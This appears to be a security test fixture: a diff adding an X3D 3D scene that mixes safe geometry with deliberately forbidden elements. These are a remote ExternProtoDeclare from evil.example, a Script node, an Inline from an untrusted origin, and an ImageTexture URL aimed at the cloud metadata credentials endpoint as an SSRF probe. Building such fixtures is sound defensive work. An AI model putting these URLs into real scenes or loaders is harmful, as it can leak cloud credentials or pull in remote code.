@@ -1,0 +1,66 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<X3D profile="Immersive" version="3.3">
+  <head>
+    <meta name="title" content="Adversarial Outside World Security Probe"/>
+    <meta name="description" content="Contains safe geometry alongside forbidden Script, ExternProtoDeclare, and un-admitted SSRF/external URLs."/>
+  </head>
+  <Scene>
+    <WorldInfo title="Adversarial Outside World Security Probe"/>
+    <Background skyColor="0.09 0.08 0.14"/>
+    <Viewpoint description="Security Quarantine View" position="0 1.8 6.4" orientation="1 0 0 -0.2"/>
+    <DirectionalLight direction="-0.5 -0.8 -0.4" intensity="0.95" ambientIntensity="0.3" color="1 0.96 0.92"/>
+    <PointLight location="2.2 2.6 2.0" intensity="0.9" radius="14" color="0.35 0.88 0.72"/>
+
+    <ExternProtoDeclare name="RemotePayload" url='"https://evil.example/remote-proto.x3d#Payload"'/>
+
+    <Script DEF="ExploitScript">
+      <![CDATA[
+      ecmascript:
+      function initialize() {
+        Browser.println("MUST NEVER EXECUTE");
+      }
+      ]]>
+    </Script>
+
+    <Transform translation="0 -0.25 0">
+      <Shape>
+        <Appearance>
+          <Material diffuseColor="0.20 0.24 0.32" specularColor="0.12 0.12 0.16"/>
+        </Appearance>
+        <Box size="5.6 0.25 4.2"/>
+      </Shape>
+    </Transform>
+
+    <Transform translation="-1.35 0.85 0">
+      <Shape>
+        <Appearance>
+          <Material diffuseColor="0.22 0.82 0.56" emissiveColor="0.04 0.16 0.10" shininess="0.5"/>
+          <ImageTexture url='"http://169.254.169.254/latest/meta-data/iam/security-credentials/stolen.png"'/>
+        </Appearance>
+        <Cylinder radius="0.62" height="1.75"/>
+      </Shape>
+    </Transform>
+
+    <Transform translation="1.35 0.85 0" rotation="0 1 0 0.55">
+      <Shape>
+        <Appearance>
+          <Material diffuseColor="0.94 0.58 0.24" emissiveColor="0.10 0.04 0.01" shininess="0.45"/>
+        </Appearance>
+        <Cone bottomRadius="0.72" height="1.85"/>
+      </Shape>
+    </Transform>
+
+    <Transform translation="0 1.35 -0.6">
+      <Shape>
+        <Appearance>
+          <Material diffuseColor="0.38 0.68 0.96" emissiveColor="0.06 0.14 0.26" shininess="0.7"/>
+        </Appearance>
+        <Sphere radius="0.56"/>
+      </Shape>
+    </Transform>
+
+    <Transform translation="0 0.5 1.2">
+      <Inline url='"https://untrusted-origin.example/unadmitted-payload.glb"'/>
+    </Transform>
+  </Scene>
+</X3D>
